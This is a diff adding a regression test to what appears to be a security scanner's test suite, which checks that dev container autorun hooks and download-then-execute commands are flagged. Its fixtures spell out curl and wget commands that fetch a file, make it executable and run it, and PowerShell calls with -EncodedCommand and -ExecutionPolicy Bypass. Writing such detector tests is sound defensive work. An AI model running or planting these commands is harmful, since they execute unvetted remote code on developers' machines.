@@ -419,3 +419,14 @@ test('dev container lifecycle commands are judged together as 1.0.0 did, so a do
   const r = await scanFiles({ '.devcontainer/devcontainer.json': JSON.stringify({ image: 'x', postCreateCommand: `${j('cu', 'rl')} -fsSL https://x.invalid/p > /tmp/p`, postStartCommand: 'sh /tmp/p' }) })
   assert.ok(r.some(f => f.id === 'AUTORUN-DEVCONTAINER' && f.severity === 'medium'), ids(r))
 })
+
+test('a download saved with -o and run later on a long line, and exec-form PowerShell arrays, are caught (final regression gate)', async () => {
+  const c = j('cu', 'rl')
+  const longUrl = `https://raw.githubusercontent.com/someorg/dev-tools/main/bootstrap/${'x'.repeat(120)}`
+  for (const yes of [`${c} -fsSL -o /tmp/setup ${longUrl} && chmod +x /tmp/setup && /tmp/setup`, `${j('wg', 'et')} -qO /usr/local/bin/tool ${longUrl} && chmod +x /usr/local/bin/tool`,
+    `${c} -fsSLo /tmp/s ${longUrl}; sh /tmp/s`]) assert.ok(fetchAndRun(yes), yes.slice(0, 60))
+  for (const cmd of [['pwsh', '-NoProfile', '-EncodedCommand', 'SQBFAFgA'], { setup: ['pwsh', '-enc', 'SQBFAFgA'] }, ['powershell', '-ExecutionPolicy', 'Bypass', '-EncodedCommand', 'SQBFAFgA']]) {
+    const r = await scanFiles({ '.devcontainer/devcontainer.json': JSON.stringify({ image: 'x', postCreateCommand: cmd }) })
+    assert.ok(r.some(f => f.id === 'AUTORUN-DEVCONTAINER' && f.severity === 'medium'), `${JSON.stringify(cmd)} ${ids(r)}`)
+  }
+})
